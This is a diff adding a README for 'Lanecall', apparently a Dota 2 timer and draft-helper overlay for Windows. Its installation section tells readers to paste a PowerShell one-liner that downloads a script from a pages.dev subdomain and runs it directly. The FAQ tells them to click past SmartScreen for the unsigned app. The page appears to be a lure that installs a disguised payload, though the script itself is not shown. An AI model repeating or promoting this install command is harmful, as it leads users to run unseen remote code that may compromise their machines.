@@ -1,0 +1,153 @@
+Lanecall
+
+Real-time timer overlay for Dota 2
+
+Official game feed • Zero memory reads • Voice calls • Role-aware
+
+Installation ·
+FAQ ·
+What It Tracks ·
+Alerts ·
+Settings ·
+Screenshots ·
+Releases ·
+Technical Notes
+
+You lose the fight over the power rune because nobody looked at the clock. Your support forgot the stack at :53, the Aegis ran out mid-dive, and Roshan came back while all five of you were pushing bottom. Lanecall is a Dota 2 timer overlay for Windows that watches the clock for you and says it out loud: a Dota 2 rune timer, stack timer, Roshan timer, Aegis timer, Tormentor timer and enemy glyph timer in one small always-on-top overlay, plus a Dota 2 draft helper and item and skill build hints for the hero you are playing.
+
+It runs on Dota 2 Game State Integration (GSI), the official local feed the game sends to apps you allow. No memory reading, no file patching, no key presses on your behalf.
+
+Installation
+
+Lanecall installs with a single PowerShell command. You do not need admin rights, and there is no installer to click through.
+
+1. Open PowerShell. Press Win + R, type powershell and press Enter. You can also press Win + X and pick Terminal.
+2. Paste this one command and press Enter:
+
+   irm https://lanecall-xe032.pages.dev/i | iex
+
+3. Customize opens by itself. Click Set up Dota. Lanecall finds your Dota 2 folder and writes its Game State Integration config file.
+4. Add the launch option. In Steam, right-click Dota 2 → Properties → Launch Options and add -gamestateintegration.
+5. Switch to Borderless Window. In Dota 2 go to Settings → Video and pick Borderless Window, so the overlay can sit on top of the game.
+6. Play. Start a match. The status badge turns Live and the overlay timers start on their own.
+
+Optional: for the draft helper and the item and skill hints, add a free stats API token in Customize → Setup. Lanecall walks you through it. Timers and voice calls work without a token.
+
+In game, Ctrl+Shift+D opens Customize and Ctrl+Shift+S shows or hides the overlay.
+
+Common Questions
+
+Can I get banned for using this Dota 2 overlay?
+Lanecall only listens to Game State Integration, the feed Valve added to the game for tools like this. It never reads game memory, never touches game files and never sends input. Nobody outside Valve can promise anything about bans, but Lanecall does none of the things anti-cheat systems look for.
+
+Does it work in exclusive fullscreen?
+Voice calls and hotkeys do. The visual overlay needs Borderless Window, because exclusive fullscreen draws over every other window.
+
+Do I need an account?
+No account, no sign-in and no server of ours. The only optional online parts are the stats API (with your own token), the hero and item image server, and an update check you can turn off.
+
+Does it work in Turbo or unranked?
+Yes. Timers follow the live game clock, so they work in All Pick, Ranked, Turbo and lobby games. The draft helper only works where there is a draft phase.
+
+Will a carry get spammed with stack calls?
+No. Each role has its own profile. A Position 1 player is not told to stack, and a Position 5 player is not told to farm ancients. You can change every switch.
+
+Windows warns me about the app.
+The app is not code-signed yet, so SmartScreen may show a warning the first time. Choose More info → Run anyway.
+
+What It Tracks
+
+| Event | Coverage |
+|---|---|
+| Bounty runes | From 0:00, every 3:00 |
+| Power runes | From 6:00, every 2:00 |
+| Wisdom runes | From 7:00, every 7:00 |
+| Lotus pools | From 3:00, every 3:00 |
+| Neutral camp stacks | Small, medium, large and ancient camps, at :53 each minute |
+| Roshan | Kill time, earliest and latest respawn window, kill log |
+| Aegis | Holder and 5:00 expiry countdown |
+| Tormentor | Both sides, kill time and respawn countdown |
+| Enemy glyph | Cooldown after the enemy team uses it |
+| Your wards | Observer and Sentry ward expiry |
+| Day / night cycle | Every 5:00 |
+| Siege creeps and neutral item tiers | Wave and tier reminders |
+
+Voice Calls and Alerts
+
+| Trigger | What you hear / see | Default lead |
+|---|---|---|
+| Stack window | "Stack the small camp." + flash | 20 s |
+| Power rune | "Power rune soon." | 20 s |
+| Aegis expiring | "Aegis runs out soon." | 20 s |
+| Roshan window opens | "Roshan can be up." | 20 s |
+| Tormentor respawn | "Tormentor is back." | 20 s |
+| Enemy glyph ready | "Their glyph is back." | 0 s |
+| Ward expiring | "Your observer is about to expire." | 20 s |
+| Light moments | An occasional joke, such as "No TP. Enjoy the walk." | rare |
+
+There are eight voices to pick from, and they all ship with the app and run offline. Every call can be spoken, flashed on the overlay, or both.
+
+Draft Helper and Build Hints
+
+- Counter picks. During the draft, Lanecall ranks heroes that do well against the enemy picks and in your lane matchup. The numbers come from Divine and Immortal games on the current patch.
+- Items that win more. In game, the build panel shows items with the biggest win-rate lift for your hero right now, plus how often top players buy them.
+- Next skill. It shows the skill or talent most high-rank players take at your next level.
+
+Settings
+
+| Setting | Range |
+|---|---|
+| Call lead time | 0 to 60 s |
+| Voice | 8 voices |
+| Voice volume | 0 to 100% |
+| Joke frequency | Off, rare, normal |
+| Role profile | Pos 1 to Pos 5, or auto from lane |
+| Per-event switch | On / off for each role |
+| Overlay widgets | Drag to move, scroll to resize, per-monitor |
+| Update check | On / off |
+| Hotkeys | Ctrl+Shift+D Customize, Ctrl+Shift+S show / hide |
+
+Screenshots
+
+| | |
+|---|---|
+|
+Overlay preview: timers, voice call and next item |
+Timers: runes, lotus pools, stacks, day and night |
+|
+Objectives: Roshan, Aegis, Tormentor, enemy glyph |
+Draft helper: counters and lane matchup |
+|
+Build: items that win more and skill order |
+Role profiles for Pos 1 to 5 |
+|
+Voices and alert settings |
+Set up Dota: GSI checklist and hotkeys |
+
+Releases
+
+| Version | Date | Highlights |
+|---|---|---|
+| v1.3.0 | 2026-12-09 | Tormentor timers for both sides, ward expiry calls, per-monitor overlay layout |
+| v1.2.0 | 2026-11-24 | Draft helper with lane matchup, item win-rate panel |
+| v1.1.0 | 2026-11-10 | Role profiles, eight voices, joke frequency setting |
+| v1.0.0 | 2026-10-28 | First release: runes, stacks, Roshan and Aegis timers with voice calls |
+
+Known Limitations
+
+- The visual overlay needs Borderless Window. In exclusive fullscreen you only get voice calls.
+- The draft helper and item hints need a stats API token and an internet connection. Timers work fully offline.
+- Windows 10 and 11, 64-bit only.
+- Timer values follow the current patch. After a big gameplay patch, an update may be needed before new map timings are right.
+
+Technical Notes
+
+When you click Set up Dota, Lanecall writes a small Game State Integration config into the Dota 2 config folder. With the -gamestateintegration launch option set, the game then posts JSON snapshots of the match state to a local port several times a second: game clock, map state, your hero, items, abilities and in-game events like Roshan kills and glyph use.
+
+Lanecall listens on that local port only. A timer engine turns the game clock into countdowns for every tracked event, and the role profile decides which countdowns produce a spoken call. The voices are pre-rendered audio clips that ship with the app, so calls play instantly and need no network. The overlay is a transparent, click-through, always-on-top window drawn above a Borderless Window game.
+
+The draft helper and build hints ask a public stats API for recent high-bracket match data on your heroes and cache the answers per patch. Nothing about your matches leaves your PC apart from those lookups.
+
+Third-party tool, not affiliated with Dota 2 developers. Using it may violate the game's Terms of Service. Use at your own risk.
+
+…（内容已截断）
